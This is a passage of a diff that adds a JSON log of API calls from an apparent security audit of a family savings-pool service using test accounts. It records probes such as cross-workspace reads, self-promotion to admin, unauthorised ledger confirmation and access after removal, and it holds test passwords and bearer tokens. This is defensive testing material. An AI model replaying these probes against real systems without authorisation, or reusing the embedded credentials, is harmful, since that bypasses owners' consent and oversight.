+            "proxy_managed_by": null,
+            "relationship_to_head": null,
+            "relationship_category": "other",
+            "last_contribution_date": null,
+            "contribution_streak_months": 0
+          },
+          "workspace": {
+            "id": "69a87877-cb2c-4931-9f4c-1698c55ef270",
+            "name": "Audit secB Family",
+            "avatar_url": null,
+            "created_at": "2026-12-11T05:22:49.920852+00:00",
+            "created_by": "741bdab9-a964-410a-b971-c8a47c78ad94",
+            "deleted_at": null,
+            "updated_at": "2026-12-11T05:22:49.920852+00:00",
+            "visibility": "private",
+            "description": null,
+            "family_type": "extended",
+            "bank_details": {},
+            "base_currency": "NGN"
+          }
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/workspaces/69a87877-cb2c-4931-9f4c-1698c55ef270/containers",
+      "status": 201,
+      "body": {
+        "name": "Audit secB Pool",
+        "container_type": "event",
+        "enable_money": true,
+        "budget_target": 100000,
+        "budget_currency": "NGN"
+      },
+      "response": {
+        "data": {
+          "container": {
+            "id": "fe07361c-4e87-419c-b0f2-385597b4503d",
+            "workspace_id": "69a87877-cb2c-4931-9f4c-1698c55ef270",
+            "name": "Audit secB Pool",
+            "subtitle": null,
+            "description": null,
+            "cover_photos": [],
+            "container_type": "event",
+            "enable_money": true,
+            "enable_tasks": false,
+            "event_date": null,
+            "event_type": null,
+            "event_type_category": "other",
+            "recurrence_cadence": null,
+            "recurrence_days": null,
+            "recurrence_start": null,
+            "recurrence_end": null,
+            "carry_forward_unpaid": false,
+            "auto_generate_cycles": true,
+            "budget_target": 100000,
+            "budget_currency": "NGN",
+            "public_token": null,
+            "public_show_names": true,
+            "status": "active",
+            "outcome_details": null,
+            "outcome_files": [],
+            "converted_from_id": null,
+            "created_by": "eead2baf-62a2-4f32-b5f2-47de47d9bfc0",
+            "created_at": "2026-12-11T05:22:49.94996+00:00",
+            "updated_at": "2026-12-11T05:22:49.94996+00:00",
+            "completed_at": null,
+            "deleted_at": null
+          }
+        }
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/v1/workspaces/69a87877-cb2c-4931-9f4c-1698c55ef270/members",
+      "status": 200,
+      "response": {
+        "data": {
+          "members": [
+            {
+              "id": "eead2baf-62a2-4f32-b5f2-47de47d9bfc0",
+              "workspace_id": "69a87877-cb2c-4931-9f4c-1698c55ef270",
+              "user_id": "741bdab9-a964-410a-b971-c8a47c78ad94",
+              "role": "admin",
+              "display_name": "Ada Admin secB",
+              "relationship_to_head": null,
+              "relationship_category": "other",
+              "date_of_birth": null,
+              "is_proxy": false,
+              "proxy_managed_by": null,
+              "admin_notes": null,
+              "invite_status": "accepted",
+              "invited_at": null,
+              "joined_at": "2026-12-11T05:22:49.920852+00:00",
+              "last_active_at": null,
+              "contribution_streak_months": 0,
+              "last_contribution_date": null,
+              "is_active": true,
+              "created_at": "2026-12-11T05:22:49.920852+00:00",
+              "updated_at": "2026-12-11T05:22:49.920852+00:00",
+              "deleted_at": null,
+              "email": "audit+secB-admin-mxijhyog@kith.test",
+              "country_of_residence": "Nigeria",
+              "timezone": "UTC"
+            }
+          ],
+          "meta": {
+            "total": 1,
+            "admins_count": 1,
+            "proxy_count": 0,
+            "active_count": 1
+          }
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/workspaces/69a87877-cb2c-4931-9f4c-1698c55ef270/containers/fe07361c-4e87-419c-b0f2-385597b4503d/participants",
+      "status": 201,
+      "body": {
+        "participants": [
+          {
+            "workspace_member_id": "eead2baf-62a2-4f32-b5f2-47de47d9bfc0",
+            "money_enabled": true
+          }
+        ]
+      },
+      "response": {
+        "data": {
+          "added": [
+            {
+              "id": "ca0d21d3-42e0-4acc-8943-14b9fb882583",
+              "container_id": "fe07361c-4e87-419c-b0f2-385597b4503d",
+              "workspace_member_id": "eead2baf-62a2-4f32-b5f2-47de47d9bfc0",
+              "role": null,
+              "money_enabled": true,
+              "tasks_enabled": false,
+              "notes": null,
+              "exclude_from_public": false,
+              "added_at": "2026-12-11T05:22:49.999447+00:00",
+              "added_by": "eead2baf-62a2-4f32-b5f2-47de47d9bfc0"
+            }
+          ],
+          "skipped_already_present": 0,
+          "skipped_invalid_member": 0
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/containers/c5a79d16-040d-494a-b4fe-f1561ef07228/ledger",
+      "status": 201,
+      "body": {
+        "entry_type": "contribution",
+        "original_amount": 5000,
+        "original_currency": "NGN",
+        "base_amount": 5000,
+        "contributor_id": "deabf9e4-bbc9-43bc-9938-331c2e5ff0e9",
+        "note": "private"
+      },
+      "response": {
+        "data": {
+          "entry": {
+            "id": "9c72e323-ee58-46c0-a590-10fd242962b4",
+            "note": "private",
+            "proofs": [],
+            "status": "confirmed",
+            "cycle_id": null,
+            "is_crypto": false,
+            "entry_type": "contribution",
+            "base_amount": 5000,
+            "recorded_at": "2026-12-11T05:22:50.027411+00:00",
+            "recorded_by": "22cee009-2744-4ff1-92d3-3ebc95bb8ae3",
+            "confirmed_at": "2026-12-11T05:22:50.026+00:00",
+            "confirmed_by": "22cee009-2744-4ff1-92d3-3ebc95bb8ae3",
+            "container_id": "c5a79d16-040d-494a-b4fe-f1561ef07228",
+            "workspace_id": "0e87c4ca-fb61-4428-a0e5-376c511fb14c",
+            "contributor_id": "deabf9e4-bbc9-43bc-9938-331c2e5ff0e9",
+            "payment_method": null,
+            "idempotency_key": null,
+            "original_amount": 5000,
+            "corrects_entry_id": null,
+            "original_currency": "NGN"
+          }
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/containers/c5a79d16-040d-494a-b4fe-f1561ef07228/ledger",
+      "status": 201,
+      "body": {
+        "entry_type": "contribution",
+        "original_amount": 800,
+        "original_currency": "NGN",
+        "base_amount": 800,
+        "note": "anon-target"
+      },
+      "response": {
+        "data": {
+          "entry": {
+            "id": "efd709dd-980d-46aa-b388-fb6fce068c11",
+            "note": "anon-target",
+            "proofs": [],
+            "status": "pending",
+            "cycle_id": null,
+            "is_crypto": false,
+            "entry_type": "contribution",
+            "base_amount": 800,
+            "recorded_at": "2026-12-11T05:22:50.069715+00:00",
+            "recorded_by": "df15a322-3ca1-464f-805b-b61b737158ed",
+            "confirmed_at": null,
+            "confirmed_by": null,
+            "container_id": "c5a79d16-040d-494a-b4fe-f1561ef07228",
+            "workspace_id": "0e87c4ca-fb61-4428-a0e5-376c511fb14c",
+            "contributor_id": "df15a322-3ca1-464f-805b-b61b737158ed",
+            "payment_method": null,
+            "idempotency_key": null,
+            "original_amount": 800,
+            "corrects_entry_id": null,
+            "original_currency": "NGN"
+          }
+        }
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c",
+      "status": 404,
+      "response": {
+        "error": {
+          "code": "NOT_FOUND",
+          "message": "Workspace not found"
+        }
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/containers/c5a79d16-040d-494a-b4fe-f1561ef07228/ledger",
+      "status": 404,
+      "response": {
+        "error": {
+          "code": "NOT_FOUND",
+          "message": "Workspace not found"
+        }
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/v1/workspaces/69a87877-cb2c-4931-9f4c-1698c55ef270/containers/c5a79d16-040d-494a-b4fe-f1561ef07228/ledger",
+      "status": 404,
+      "response": {
+        "error": {
+          "code": "NOT_FOUND",
+          "message": "Container not found"
+        }
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/v1/workspaces/69a87877-cb2c-4931-9f4c-1698c55ef270/containers/c5a79d16-040d-494a-b4fe-f1561ef07228/ledger/9c72e323-ee58-46c0-a590-10fd242962b4",
+      "status": 404,
+      "response": {
+        "error": {
+          "code": "NOT_FOUND",
+          "message": "Container not found"
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/workspaces/69a87877-cb2c-4931-9f4c-1698c55ef270/containers/fe07361c-4e87-419c-b0f2-385597b4503d/ledger/9c72e323-ee58-46c0-a590-10fd242962b4/confirm",
+      "status": 404,
+      "body": {},
+      "response": {
+        "error": {
+          "code": "NOT_FOUND",
+          "message": "Entry not found"
+        }
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/containers/c5a79d16-040d-494a-b4fe-f1561ef07228/ledger/9c72e323-ee58-46c0-a590-10fd242962b4",
+      "status": 403,
+      "response": {
+        "error": {
+          "code": "FORBIDDEN",
+          "message": "Access denied"
+        }
+      }
+    },
+    {
+      "method": "PATCH",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/members/df15a322-3ca1-464f-805b-b61b737158ed",
+      "status": 403,
+      "body": {
+        "role": "admin"
+      },
+      "response": {
+        "error": {
+          "code": "FORBIDDEN",
+          "message": "Field 'role' can only be edited by admins"
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/containers/c5a79d16-040d-494a-b4fe-f1561ef07228/ledger/9c72e323-ee58-46c0-a590-10fd242962b4/confirm",
+      "status": 403,
+      "body": {},
+      "response": {
+        "error": {
+          "code": "FORBIDDEN",
+          "message": "Admin access required"
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/containers/c5a79d16-040d-494a-b4fe-f1561ef07228/ledger",
+      "status": 201,
+      "body": {
+        "entry_type": "contribution",
+        "original_amount": 999,
+        "original_currency": "NGN",
+        "base_amount": 999,
+        "contributor_id": "deabf9e4-bbc9-43bc-9938-331c2e5ff0e9",
+        "note": "on behalf of someone else"
+      },
+      "response": {
+        "data": {
+          "entry": {
+            "id": "c7f274c2-7f69-43fb-af6a-814fdcd30b0d",
+            "note": "on behalf of someone else",
+            "proofs": [],
+            "status": "pending",
+            "cycle_id": null,
+            "is_crypto": false,
+            "entry_type": "contribution",
+            "base_amount": 999,
+            "recorded_at": "2026-12-11T05:23:21.309169+00:00",
+            "recorded_by": "df15a322-3ca1-464f-805b-b61b737158ed",
+            "confirmed_at": null,
+            "confirmed_by": null,
+            "container_id": "c5a79d16-040d-494a-b4fe-f1561ef07228",
+            "workspace_id": "0e87c4ca-fb61-4428-a0e5-376c511fb14c",
+            "contributor_id": "df15a322-3ca1-464f-805b-b61b737158ed",
+            "payment_method": null,
+            "idempotency_key": null,
+            "original_amount": 999,
+            "corrects_entry_id": null,
+            "original_currency": "NGN"
+          }
+        }
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/members/deabf9e4-bbc9-43bc-9938-331c2e5ff0e9/contribution-summary",
+      "status": 200,
+      "response": {
+        "data": {
+          "total_containers": 1,
+          "total_confirmed_count": 1,
+          "total_paid_base_currency": 5000,
+          "last_contribution_date": "2026-12-11",
+          "containers": [
+            {
+              "container_name": "Audit secA Pool",
+              "paid_base_amount": 5000,
+              "target_amount": 10000,
+              "target_currency": "NGN",
+              "status": "pending"
+            }
+          ]
+        }
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/members/deabf9e4-bbc9-43bc-9938-331c2e5ff0e9",
+      "status": 200,
+      "response": {
+        "data": {
+          "member": {
+            "id": "deabf9e4-bbc9-43bc-9938-331c2e5ff0e9",
+            "workspace_id": "0e87c4ca-fb61-4428-a0e5-376c511fb14c",
+            "user_id": "08bc9ee2-2d5b-435c-8694-767f656a93de",
+            "role": "member",
+            "display_name": "Member1 secA",
+            "relationship_to_head": null,
+            "relationship_category": "other",
+            "date_of_birth": null,
+            "is_proxy": false,
+            "proxy_managed_by": null,
+            "invite_status": "accepted",
+            "invited_at": "2026-12-11T05:22:49.681+00:00",
+            "joined_at": "2026-12-11T05:22:49.681+00:00",
+            "last_active_at": null,
+            "contribution_streak_months": 0,
+            "last_contribution_date": null,
+            "is_active": true,
+            "created_at": "2026-12-11T05:22:49.68397+00:00",
+            "updated_at": "2026-12-11T05:22:49.68397+00:00",
+            "deleted_at": null,
+            "email": "audit+secA-m1-mxijhyog@kith.test",
+            "country_of_residence": "Nigeria",
+            "timezone": "UTC",
+            "bio": null
+          }
+        }
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/members",
+      "status": 200,
+      "response": {
+        "data": {
+          "members": [
+            {
+              "id": "22cee009-2744-4ff1-92d3-3ebc95bb8ae3",
+              "workspace_id": "0e87c4ca-fb61-4428-a0e5-376c511fb14c",
+              "user_id": "e3bccecc-2792-4c55-99c5-601c5b835f0f",
+              "role": "admin",
+              "display_name": "Ada Admin secA",
+              "relationship_to_head": null,
+              "relationship_category": "other",
+              "date_of_birth": null,
+              "is_proxy": false,
+              "proxy_managed_by": null,
+              "invite_status": "accepted",
+              "invited_at": null,
+              "joined_at": "2026-12-11T05:22:49.351368+00:00",
+              "last_contribution_date": null,
+              "is_active": true,
+              "created_at": "2026-12-11T05:22:49.351368+00:00",
+              "updated_at": "2026-12-11T05:22:49.351368+00:00",
+              "deleted_at": null,
+              "email": "audit+secA-admin-mxijhyog@kith.test",
+              "country_of_residence": "Nigeria",
+              "timezone": "UTC"
+            },
+            {
+              "id": "df15a322-3ca1-464f-805b-b61b737158ed",
+              "workspace_id": "0e87c4ca-fb61-4428-a0e5-376c511fb14c",
+              "user_id": "e5433682-2a22-40df-a1ba-d4e4b0d81c20",
+              "role": "member",
+              "display_name": "Member0 secA",
+              "relationship_to_head": null,
+              "relationship_category": "other",
+              "date_of_birth": null,
+              "is_proxy": false,
+              "proxy_managed_by": null,
+              "invite_status": "accepted",
+              "invited_at": "2026-12-11T05:22:49.514+00:00",
+              "joined_at": "2026-12-11T05:22:49.514+00:00",
+              "last_contribution_date": null,
+              "is_active": true,
+              "created_at": "2026-12-11T05:22:49.516416+00:00",
+              "updated_at": "2026-12-11T05:22:50.115301+00:00",
+              "deleted_at": null,
+              "email": "audit+secA-m0-mxijhyog@kith.test",
+              "country_of_residence": "Nigeria",
+              "timezone": "UTC"
+            },
+            {
+              "id": "deabf9e4-bbc9-43bc-9938-331c2e5ff0e9",
+              "workspace_id": "0e87c4ca-fb61-4428-a0e5-376c511fb14c",
+              "user_id": "08bc9ee2-2d5b-435c-8694-767f656a93de",
+              "role": "member",
+              "display_name": "Member1 secA",
+              "relationship_to_head": null,
+              "relationship_category": "other",
+              "date_of_birth": null,
+              "is_proxy": false,
+              "proxy_managed_by": null,
+              "invite_status": "accepted",
+              "invited_at": "2026-12-11T05:22:49.681+00:00",
+              "joined_at": "2026-12-11T05:22:49.681+00:00",
+              "last_contribution_date": null,
+              "is_active": true,
+              "created_at": "2026-12-11T05:22:49.68397+00:00",
+              "updated_at": "2026-12-11T05:22:49.68397+00:00",
+              "deleted_at": null,
+              "email": "audit+secA-m1-mxijhyog@kith.test",
+              "country_of_residence": "Nigeria",
+              "timezone": "UTC"
+            }
+          ],
+          "meta": {
+            "total": 3,
+            "admins_count": 1,
+            "proxy_count": 0,
+            "active_count": 3
+          }
+        }
+      }
+    },
+    {
+      "method": "DELETE",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/members/deabf9e4-bbc9-43bc-9938-331c2e5ff0e9",
+      "status": 200,
+      "response": {
+        "data": {
+          "message": "Member removed."
+        }
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/containers/c5a79d16-040d-494a-b4fe-f1561ef07228/ledger",
+      "status": 404,
+      "response": {
+        "error": {
+          "code": "NOT_FOUND",
+          "message": "Workspace not found"
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/containers/c5a79d16-040d-494a-b4fe-f1561ef07228/ledger",
+      "status": 404,
+      "body": {
+        "entry_type": "contribution",
+        "original_amount": 31337,
+        "original_currency": "NGN",
+        "base_amount": 31337,
+        "note": "after removal"
+      },
+      "response": {
+        "error": {
+          "code": "NOT_FOUND",
+          "message": "Workspace not found"
+        }
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/v1/workspaces/0e87c4ca-fb61-4428-a0e5-376c511fb14c/containers/c5a79d16-040d-494a-b4fe-f1561ef07228/ledger",
+      "status": 404,
+      "response": {
+        "error": {
+          "code": "NOT_FOUND",
+          "message": "Workspace not found"
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/auth/signup",
+      "status": 201,
+      "body": {
+        "email": "audit+secLast-admin-mxijhyog@kith.test",
+        "password": "AuditPass123",
+        "full_name": "Ada Admin secLast",
+        "country_of_residence": "Nigeria"
+      },
+      "response": {
+        "data": {
+          "message": "Account created successfully.",
+          "profile_setup_required": false,
+          "access_token": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiI2ZDMxZDY1NC1jYjQ5LTRlMmMtYmYzNC00M2MyMDYyYWJkMTgiLCJhdWQiOiJhdXRoZW50aWNhdGVkIiwiZXhwIjoxNzk2OTcwMjMyLCJpYXQiOjE3OTY5NjY2MzIsImVtYWlsIjoiYXVkaXQrc2VjbGFzdC1hZG1pbi1teGlqaHlvZ0BraXRoLnRlc3QiLCJwaG9uZSI6IiIsImFwcF9tZXRhZGF0YSI6eyJwcm92aWRlciI6ImVtYWlsIiwicHJvdmlkZXJzIjpbImVtYWlsIl19LCJ1c2VyX21ldGFkYXRhIjp7ImVtYWlsIjoiYXVkaXQrc2VjbGFzdC1hZG1pbi1teGlqaHlvZ0BraXRoLnRlc3QiLCJlbWFpbF92ZXJpZmllZCI6dHJ1ZSwiZnVsbF9uYW1lIjoiQWRhIEFkbWluIHNlY0xhc3QiLCJwaG9uZV92ZXJpZmllZCI6ZmFsc2UsInByb3ZpZGVyIjoiZW1haWwiLCJzdWIiOiI2ZDMxZDY1NC1jYjQ5LTRlMmMtYmYzNC00M2MyMDYyYWJkMTgifSwicm9sZSI6ImF1dGhlbnRpY2F0ZWQiLCJhYWwiOiJhYWwxIiwiYW1yIjpbeyJtZXRob2QiOiJwYXNzd29yZCIsInRpbWVzdGFtcCI6MTc5Njk2NjYzMn1dLCJzZXNzaW9uX2lkIjoiNzBiNjVjODMtOTRlOC00OWQzLThkNWMtMGQzMmI1MDgwN2FlIiwiaXNfYW5vbnltb3VzIjpmYWxzZX0.bon56WRuMCVkgt83eJeUdPa6PAh0fHntD05yvsZqQ4g",
+          "expires_in": 3600,
+          "token_type": "Bearer",
+          "user": {
+            "id": "6d31d654-cb49-4e2c-bf34-43c2062abd18",
+            "email": "audit+seclast-admin-mxijhyog@kith.test",
+            "full_name": "Ada Admin secLast"
+          }
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/workspaces",
+      "status": 201,
+      "body": {
+        "name": "Audit secLast Family",
+        "base_currency": "NGN"
+      },
+      "response": {
+        "data": {
+          "member": {
+            "id": "3800d535-80c0-4d3b-8867-60d7f32d6002",
+            "role": "admin",
+            "user_id": "6d31d654-cb49-4e2c-bf34-43c2062abd18",
+            "is_proxy": false,
+            "is_active": true,
+            "joined_at": "2026-12-11T05:23:52.605695+00:00",
+            "created_at": "2026-12-11T05:23:52.605695+00:00",
+            "deleted_at": null,
+            "invited_at": null,
+            "updated_at": "2026-12-11T05:23:52.605695+00:00",
+            "admin_notes": null,
+            "display_name": "Ada Admin secLast",
+            "workspace_id": "563bf923-9d83-416f-9834-0063575187fb",
+            "date_of_birth": null,
+            "invite_status": "accepted",
+            "last_active_at": null,
+            "proxy_managed_by": null,
+            "relationship_to_head": null,
+            "relationship_category": "other",
+            "last_contribution_date": null,
+            "contribution_streak_months": 0
+          },
+          "workspace": {
+            "id": "563bf923-9d83-416f-9834-0063575187fb",
+            "name": "Audit secLast Family",
+            "avatar_url": null,
+            "created_at": "2026-12-11T05:23:52.605695+00:00",
+            "created_by": "6d31d654-cb49-4e2c-bf34-43c2062abd18",
+            "deleted_at": null,
+            "updated_at": "2026-12-11T05:23:52.605695+00:00",
+            "visibility": "private",
+            "description": null,
+            "family_type": "extended",
+            "bank_details": {},
+            "base_currency": "NGN"
+          }
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/auth/signup",
+      "status": 201,
+      "body": {
+        "email": "audit+secLast-m0-mxijhyog@kith.test",
+        "password": "AuditPass123",
+        "full_name": "Member0 secLast",
+        "country_of_residence": "Nigeria"
+      },
+      "response": {
+        "data": {
+          "message": "Account created successfully.",
+          "profile_setup_required": false,
+          "access_token": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMWZmMWYxNi0zNWNiLTQwYjctOWJiZi1kMzI5NzRiM2E5NWEiLCJhdWQiOiJhdXRoZW50aWNhdGVkIiwiZXhwIjoxNzk2OTcwMjMyLCJpYXQiOjE3OTY5NjY2MzIsImVtYWlsIjoiYXVkaXQrc2VjbGFzdC1tMC1teGlqaHlvZ0BraXRoLnRlc3QiLCJwaG9uZSI6IiIsImFwcF9tZXRhZGF0YSI6eyJwcm92aWRlciI6ImVtYWlsIiwicHJvdmlkZXJzIjpbImVtYWlsIl19LCJ1c2VyX21ldGFkYXRhIjp7ImVtYWlsIjoiYXVkaXQrc2VjbGFzdC1tMC1teGlqaHlvZ0BraXRoLnRlc3QiLCJlbWFpbF92ZXJpZmllZCI6dHJ1ZSwiZnVsbF9uYW1lIjoiTWVtYmVyMCBzZWNMYXN0IiwicGhvbmVfdmVyaWZpZWQiOmZhbHNlLCJwcm92aWRlciI6ImVtYWlsIiwic3ViIjoiMTFmZjFmMTYtMzVjYi00MGI3LTliYmYtZDMyOTc0YjNhOTVhIn0sInJvbGUiOiJhdXRoZW50aWNhdGVkIiwiYWFsIjoiYWFsMSIsImFtciI6W3sibWV0aG9kIjoicGFzc3dvcmQiLCJ0aW1lc3RhbXAiOjE3OTY5NjY2MzJ9XSwic2Vzc2lvbl9pZCI6ImU4NThkZjFiLWE2MWMtNDJmNi05N2Y0LTBkYTc0YmQwZjUzMSIsImlzX2Fub255bW91cyI6ZmFsc2V9.6l3cTP3_IV1Vh_gHFvmcAGhxSyBOW4e1n-vkuNaZzwM",
+          "expires_in": 3600,
+          "token_type": "Bearer",
+          "user": {
+            "id": "11ff1f16-35cb-40b7-9bbf-d32974b3a95a",
+            "email": "audit+seclast-m0-mxijhyog@kith.test",
+            "full_name": "Member0 secLast"
+          }
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/workspaces/563bf923-9d83-416f-9834-0063575187fb/invites",
+      "status": 201,
+      "body": {},
+      "response": {
+        "data": {
+          "token": "201fed46cf1578c11663a7c42286ce853d39f79927c9353e",
+          "invite_url": "http://localhost:5173/invite/201fed46cf1578c11663a7c42286ce853d39f79927c9353e",
+          "expires_at": "2026-12-18T05:23:52.700Z"
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/invites/201fed46cf1578c11663a7c42286ce853d39f79927c9353e/accept",
+      "status": 200,
+      "body": {},
+      "response": {
+        "data": {
+          "workspace": {
+            "id": "563bf923-9d83-416f-9834-0063575187fb",
+            "name": "Audit secLast Family",
+            "avatar_url": null,
+            "created_at": "2026-12-11T05:23:52.605695+00:00",
+            "created_by": "6d31d654-cb49-4e2c-bf34-43c2062abd18",
+            "deleted_at": null,
+            "updated_at": "2026-12-11T05:23:52.605695+00:00",
+            "visibility": "private",
+            "description": null,
+            "family_type": "extended",
+            "bank_details": {},
+            "base_currency": "NGN"
+          },
+          "member": {
+            "id": "132c9729-d8ed-4286-ade8-8600fec908f6",
+            "workspace_id": "563bf923-9d83-416f-9834-0063575187fb",
+            "user_id": "11ff1f16-35cb-40b7-9bbf-d32974b3a95a",
+            "role": "member",
+            "display_name": "Member0 secLast",
+            "relationship_to_head": null,
+            "relationship_category": "other",
+            "date_of_birth": null,
+            "is_proxy": false,
+            "proxy_managed_by": null,
+            "admin_notes": null,
+            "invite_status": "accepted",
+            "invited_at": "2026-12-11T05:23:52.724+00:00",
+            "joined_at": "2026-12-11T05:23:52.724+00:00",
+            "last_active_at": null,
+            "contribution_streak_months": 0,
+            "last_contribution_date": null,
+            "is_active": true,
+            "created_at": "2026-12-11T05:23:52.725366+00:00",
+            "updated_at": "2026-12-11T05:23:52.725366+00:00",
+            "deleted_at": null
+          }
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/workspaces/563bf923-9d83-416f-9834-0063575187fb/containers",
+      "status": 201,
+      "body": {
+        "name": "Audit secLast Pool",
+        "container_type": "event",
+        "enable_money": true,
+        "budget_target": 100000,
+        "budget_currency": "NGN"
+      },
+      "response": {
+        "data": {
+          "container": {
+            "id": "9dcd3e1f-a765-44e7-8148-33533e9530b8",
+            "workspace_id": "563bf923-9d83-416f-9834-0063575187fb",
+            "name": "Audit secLast Pool",
+            "subtitle": null,
+            "description": null,
+            "cover_photos": [],
+            "container_type": "event",
+            "enable_money": true,
+            "enable_tasks": false,
+            "event_date": null,
+            "event_type": null,
+            "event_type_category": "other",
+            "recurrence_cadence": null,
+            "recurrence_days": null,
+            "recurrence_start": null,
+            "recurrence_end": null,
+            "carry_forward_unpaid": false,
+            "auto_generate_cycles": true,
+            "budget_target": 100000,
+            "budget_currency": "NGN",
+            "public_token": null,
+            "public_show_names": true,
+            "status": "active",
+            "outcome_details": null,
+            "outcome_files": [],
+            "converted_from_id": null,
+            "created_by": "3800d535-80c0-4d3b-8867-60d7f32d6002",
+            "created_at": "2026-12-11T05:23:52.752385+00:00",
+            "updated_at": "2026-12-11T05:23:52.752385+00:00",
+            "completed_at": null,
+            "deleted_at": null
+          }
+        }
+      }
+    },
+    {
+      "method": "GET",
+      "path": "/v1/workspaces/563bf923-9d83-416f-9834-0063575187fb/members",
+      "status": 200,
+      "response": {
+        "data": {
+          "members": [
+            {
+              "id": "3800d535-80c0-4d3b-8867-60d7f32d6002",
+              "workspace_id": "563bf923-9d83-416f-9834-0063575187fb",
+              "user_id": "6d31d654-cb49-4e2c-bf34-43c2062abd18",
+              "role": "admin",
+              "display_name": "Ada Admin secLast",
+              "relationship_to_head": null,
+              "relationship_category": "other",
+              "date_of_birth": null,
+              "is_proxy": false,
+              "proxy_managed_by": null,
+              "admin_notes": null,
+              "invite_status": "accepted",
+              "invited_at": null,
+              "joined_at": "2026-12-11T05:23:52.605695+00:00",
+              "last_active_at": null,
+              "contribution_streak_months": 0,
+              "last_contribution_date": null,
+              "is_active": true,
+              "created_at": "2026-12-11T05:23:52.605695+00:00",
+              "updated_at": "2026-12-11T05:23:52.605695+00:00",
+              "deleted_at": null,
+              "email": "audit+secLast-admin-mxijhyog@kith.test",
+              "country_of_residence": "Nigeria",
+              "timezone": "UTC"
+            },
+            {
+              "id": "132c9729-d8ed-4286-ade8-8600fec908f6",
+              "workspace_id": "563bf923-9d83-416f-9834-0063575187fb",
+              "user_id": "11ff1f16-35cb-40b7-9bbf-d32974b3a95a",
+              "role": "member",
+              "display_name": "Member0 secLast",
+              "relationship_to_head": null,
+              "relationship_category": "other",
+              "date_of_birth": null,
+              "is_proxy": false,
+              "proxy_managed_by": null,
+              "admin_notes": null,
+              "invite_status": "accepted",
+              "invited_at": "2026-12-11T05:23:52.724+00:00",
+              "joined_at": "2026-12-11T05:23:52.724+00:00",
+              "last_active_at": null,
+              "contribution_streak_months": 0,
+              "last_contribution_date": null,
+              "is_active": true,
+              "created_at": "2026-12-11T05:23:52.725366+00:00",
+              "updated_at": "2026-12-11T05:23:52.725366+00:00",
+              "deleted_at": null,
+              "email": "audit+secLast-m0-mxijhyog@kith.test",
+              "country_of_residence": "Nigeria",
+              "timezone": "UTC"
+            }
+          ],
+          "meta": {
+            "total": 2,
+            "admins_count": 1,
+            "proxy_count": 0,
+            "active_count": 2
+          }
+        }
+      }
+    },
+    {
+      "method": "POST",
+      "path": "/v1/workspaces/563bf923-9d83-416f-9834-0063575187fb/containers/9dcd3e1f-a765-44e7-8148-33533e9530b8/participants",
+      "status": 201,
+      "body": {
+        "participants": [
+          {
+            "workspace_member_id": "3800d535-80c0-4d3b-8867-60d7f32d6002",
+            "money_enabled": true
+          },
+          {
+            "workspace_member_id": "132c9729-d8ed-4286-ade8-8600fec908f6",
+            "money_enabled": true
+          }
+        ]
+      },
+      "response": {
+        "data": {
+          "added": [
+            {
+              "id": "d95327ed-aae9-4fee-aedf-a17d1bc1c30b",
+              "container_id": "9dcd3e1f-a765-44e7-8148-33533e9530b8",
+              "workspace_member_id": "3800d535-80c0-4d3b-8867-60d7f32d6002",
+              "role": null,
+              "money_enabled": true,
+              "tasks_enabled": false,
+              "notes": null,
+              "exclude_from_public": false,
+              "added_at": "2026-12-11T05:23:52.784133+00:00",
+              "added_by": "3800d535-80c0-4d3b-8867-60d7f32d6002"
+            },
+            {
+              "id": "c1079af1-3638-40db-b351-76ab672a5621",
+              "container_id": "9dcd3e1f-a765-44e7-8148-33533e9530b8",
+              "workspace_member_id": "132c9729-d8ed-4286-ade8-8600fec908f6",
+              "role": null,
+              "money_enabled": true,
+              "tasks_enabled": false,
+              "notes": null,
+              "exclude_from_public": false,
+              "added_at": "2026-12-11T05:23:52.784133+00:00",
+              "added_by": "3800d535-80c0-4d3b-8867-60d7f32d6002"
+            }
+          ],
+          "skipped_already_present": 0,
+          "skipped_invalid_member": 0
+        }
+      }
+    },
+    {
+      "method": "PATCH",
